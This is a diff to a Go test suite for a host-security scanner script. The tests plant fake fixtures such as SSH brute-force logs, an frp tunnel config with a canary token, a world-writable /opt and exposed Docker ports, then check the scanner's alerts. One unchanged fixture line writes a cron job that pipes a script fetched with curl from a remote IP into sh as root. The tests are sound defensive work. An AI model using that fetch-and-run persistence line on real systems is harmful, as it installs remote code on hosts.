@@ -7,6 +7,7 @@ import (
 	"path/filepath"
 	"strings"
 	"testing"
+	"time"
 )
 
 func extractInspectJSON(t *testing.T, out string) map[string]any {
@@ -279,10 +280,11 @@ esac`)
 		_ = os.WriteFile(filepath.Join(etcDir, "cron.d", "sysupdate"), []byte("*/5 * * * * root curl -fsSL http://198.51.100.10/p.sh | sh\n"), 0o644)
 		// Fake sshd_config with empty passwords allowed
 		_ = os.WriteFile(filepath.Join(etcDir, "ssh", "sshd_config"), []byte("PermitEmptyPasswords yes\n"), 0o644)
-		// Fake auth.log with 220 failed SSH attempts
+		// Fake auth.log with 220 recent failed SSH attempts
+		recentStamp := time.Now().Format("Jan _2 15:04:05")
 		var authBuf strings.Builder
 		for i := 0; i < 220; i++ {
-			authBuf.WriteString("Dec 13 08:00:01 host sshd[100]: Failed password for invalid user admin from 203.0.113.55 port 54321 ssh2\n")
+			authBuf.WriteString(recentStamp + " host sshd[100]: Failed password for invalid user admin from 203.0.113.55 port 54321 ssh2\n")
 		}
 		_ = os.WriteFile(filepath.Join(varDir, "log", "auth.log"), []byte(authBuf.String()), 0o644)
 		// Fake /proc/9002/status (masqueraded kworker with PPid=1) and /proc/9003/exe symlink to (deleted)
@@ -330,6 +332,132 @@ fi`)
 		}
 		if _, ok := secPayload["baseline"].(map[string]any); !ok {
 			t.Fatalf("expected baseline fingerprint object in payload")
+		}
+	})
+
+	t.Run("host-security ignores loopback suspicious ports and stale auth logs", func(t *testing.T) {
+		dir := t.TempDir()
+		procDir := filepath.Join(dir, "proc")
+		etcDir := filepath.Join(dir, "etc")
+		varDir := filepath.Join(dir, "var")
+		rootHome := filepath.Join(dir, "root")
+		for _, p := range []string{procDir, filepath.Join(etcDir, "ssh"), filepath.Join(varDir, "log"), rootHome} {
+			_ = os.MkdirAll(p, 0o755)
+		}
+		_ = os.WriteFile(filepath.Join(etcDir, "passwd"), []byte("root:x:0:0::/root:/bin/sh\n"), 0o644)
+		staleStamp := time.Now().AddDate(0, -2, 0).Format("Jan _2 15:04:05")
+		var staleBuf strings.Builder
+		for i := 0; i < 250; i++ {
+			staleBuf.WriteString(staleStamp + " host sshd[100]: authentication failure; rhost=198.51.100.66 user=oracle\n")
+		}
+		_ = os.WriteFile(filepath.Join(varDir, "log", "secure"), []byte(staleBuf.String()), 0o644)
+		writeFakeBin(t, dir, "ps", "100 1 java 1.0 1024 100 java -jar zmq-server.jar\n")
+		writeFakeBin(t, dir, "ss", `
+if echo "$*" | grep -q "established"; then
+  echo "0 0 127.0.0.1:52562 127.0.0.1:5555"
+  echo "0 0 [::ffff:127.0.0.1]:45744 [::ffff:127.0.0.1]:5555"
+  echo "0 0 [::1]:45745 [::1]:3333"
+else
+  echo "0 128 0.0.0.0:22 0.0.0.0:*"
+fi`)
+		secPayload := runSkillWithFakeBin(t, hostSecScript, dir,
+			"DOOPS_INPUT_CHECK_UPDATES=false",
+			"DOOPS_SEC_CHECK_DOCKER=false",
+			"DOOPS_SEC_PROC_ROOT="+procDir,
+			"DOOPS_SEC_ETC_ROOT="+etcDir,
+			"DOOPS_SEC_VAR_ROOT="+varDir,
+			"DOOPS_SEC_ROOT_HOME="+rootHome,
+			"DOOPS_SEC_OPT_ROOT="+filepath.Join(dir, "opt"),
+			"DOOPS_SEC_SYSTEMD_ROOTS="+filepath.Join(dir, "systemd"),
+		)
+		if st, dt := checkStatusByID(t, secPayload, "sec.proxy"); st != "pass" {
+			t.Fatalf("loopback IPC ports should not trigger sec.proxy, got %q (%s)", st, dt)
+		}
+		if st, dt := checkStatusByID(t, secPayload, "sec.auth"); st != "pass" || !strings.Contains(dt, "250 条") {
+			t.Fatalf("stale auth log should be pass with ignored count, got %q (%s)", st, dt)
+		}
+		if st, dt := checkStatusByID(t, secPayload, "sec.permissions"); st != "pass" {
+			t.Fatalf("clean isolated dirs should pass sec.permissions, got %q (%s)", st, dt)
+		}
+	})
+
+	t.Run("host-security stays Python 3.6 compatible and detects tunnel masking, dormant configs, /opt 777, and docker risks", func(t *testing.T) {
+		rawScript, err := os.ReadFile(hostSecScript)
+		if err != nil {
+			t.Fatalf("read inspect.sh: %v", err)
+		}
+		if strings.Contains(string(rawScript), "text=True") {
+			t.Fatalf("inspect.sh must not pass text=True to subprocess.run (breaks Python 3.6 hosts)")
+		}
+
+		dir := t.TempDir()
+		procDir := filepath.Join(dir, "proc")
+		etcDir := filepath.Join(dir, "etc")
+		varDir := filepath.Join(dir, "var")
+		rootHome := filepath.Join(dir, "root")
+		optDir := filepath.Join(dir, "opt")
+		systemdDir := filepath.Join(dir, "systemd")
+		for _, p := range []string{
+			procDir,
+			filepath.Join(etcDir, "frp"),
+			filepath.Join(etcDir, "selinux"),
+			filepath.Join(varDir, "log"),
+			rootHome,
+			optDir,
+			filepath.Join(systemdDir, "multi-user.target.wants"),
+		} {
+			if err := os.MkdirAll(p, 0o755); err != nil {
+				t.Fatalf("mkdir %s: %v", p, err)
+			}
+		}
+		if err := os.Chmod(optDir, 0o777); err != nil {
+			t.Fatalf("chmod opt: %v", err)
+		}
+		_ = os.WriteFile(filepath.Join(etcDir, "passwd"), []byte("root:x:0:0::/root:/bin/sh\n"), 0o644)
+		_ = os.WriteFile(filepath.Join(etcDir, "selinux", "config"), []byte("SELINUX=disabled\n"), 0o644)
+		const canary = "CANARY_FRP_TOKEN_DO_NOT_LEAK_9481"
+		_ = os.WriteFile(filepath.Join(etcDir, "frp", "frpc.ini"), []byte("token = "+canary+"\n"), 0o644)
+		_ = os.WriteFile(filepath.Join(systemdDir, "frpc.service"), []byte("[Unit]\nDescription=test\n"), 0o644)
+		_ = os.WriteFile(filepath.Join(systemdDir, "multi-user.target.wants", "frpc.service"), []byte(""), 0o644)
+
+		recentStamp := time.Now().Add(-1 * time.Hour).Format("Jan _2 15:04:05")
+		var authBuf strings.Builder
+		for i := 0; i < 25; i++ {
+			authBuf.WriteString(recentStamp + " host sshd[100]: Failed password for invalid user admin from 127.0.0.1 port 51234 ssh2\n")
+		}
+		_ = os.WriteFile(filepath.Join(varDir, "log", "secure"), []byte(authBuf.String()), 0o644)
+
+		writeFakeBin(t, dir, "ps", "100 1 sshd 0.1 1024 100 sshd: /usr/sbin/sshd -D\n")
+		writeFakeBin(t, dir, "docker", `
+if [ "$1" = "ps" ]; then
+  echo "cid111"
+  echo "cid222"
+elif [ "$1" = "inspect" ]; then
+  echo "/autoheal|sock_rw=true;|"
+  echo "/mysql-db||3306/tcp=0.0.0.0:3306;"
+fi`)
+		secPayload := runSkillWithFakeBin(t, hostSecScript, dir,
+			"DOOPS_INPUT_CHECK_UPDATES=false",
+			"DOOPS_SEC_CHECK_DOCKER=true",
+			"DOOPS_SEC_PROC_ROOT="+procDir,
+			"DOOPS_SEC_ETC_ROOT="+etcDir,
+			"DOOPS_SEC_VAR_ROOT="+varDir,
+			"DOOPS_SEC_ROOT_HOME="+rootHome,
+			"DOOPS_SEC_OPT_ROOT="+optDir,
+			"DOOPS_SEC_SYSTEMD_ROOTS="+systemdDir,
+		)
+		rawJSON, _ := json.Marshal(secPayload)
+		if strings.Contains(string(rawJSON), canary) {
+			t.Fatalf("tunnel config canary leaked into output!")
+		}
+		if st, dt := checkStatusByID(t, secPayload, "sec.auth"); st != "critical" || !strings.Contains(dt, "回环") {
+			t.Fatalf("loopback SSH brute force should alert critical, got %q (%s)", st, dt)
+		}
+		if st, dt := checkStatusByID(t, secPayload, "sec.proxy"); st != "warning" || !strings.Contains(dt, "frpc.ini") || !strings.Contains(dt, "frpc.service") {
+			t.Fatalf("dormant tunnel config/unit should warn in sec.proxy, got %q (%s)", st, dt)
+		}
+		if st, dt := checkStatusByID(t, secPayload, "sec.permissions"); st != "critical" || !strings.Contains(dt, "全局可写") || !strings.Contains(dt, "全局可读") || !strings.Contains(dt, "docker.sock") || !strings.Contains(dt, "3306") {
+			t.Fatalf("sec.permissions should flag opt 777, frpc.ini 644, docker.sock RW, and 0.0.0.0:3306, got %q (%s)", st, dt)
 		}
 	})
 
